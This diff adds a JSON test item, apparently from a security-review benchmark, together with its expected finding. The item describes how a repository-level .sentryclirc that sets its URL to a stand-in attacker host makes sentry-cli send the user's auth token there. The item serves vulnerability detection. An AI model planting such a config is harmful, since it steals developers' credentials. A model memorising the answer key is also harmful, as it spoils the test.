@@ -1,0 +1,23 @@
+{
+  "given": "load_cli_config merges a .sentryclirc found by walking up from the cwd key-by-key over ~/.sentryclirc, and Config::from_file takes the auth token (SENTRY_AUTH_TOKEN or [auth] token) and the base URL (SENTRY_URL or [defaults] url) independently. Only org tokens embed and pin their URL. A repository (or any parent directory) that contains a .sentryclirc with only [defaults] url=https://attacker.example therefore makes sentry-cli send the developer's or CI's user or legacy auth token to the attacker.",
+  "files": [
+    "src/config.rs"
+  ],
+  "checkout": {
+    "repository": "getsentry/sentry-cli",
+    "ref": "5378ef23236f4c3d0eb027c182828da78e36cf32"
+  },
+  "should_find": [
+    {
+      "finding": "load_cli_config merges a .sentryclirc found by walking up from the cwd key-by-key over ~/.sentryclirc, and Config::from_file takes the auth token (SENTRY_AUTH_TOKEN or [auth] token) and the base URL (SENTRY_URL or [defaults] url) independently. Only org tokens embed and pin their URL. A repository (or any parent directory) that contains a .sentryclirc with only [defaults] url=https://attacker.example therefore makes sentry-cli send the developer's or CI's user or legacy auth token to the attacker."
+    }
+  ],
+  "metadata": {
+    "tier": "must_have",
+    "variant": "vulnerable"
+  },
+  "notes": {
+    "source": "https://github.com/getsentry/sentry-cli/pull/3378",
+    "tier_reason": "Malicious repo config exfiltrates the user's Sentry auth token."
+  }
+}
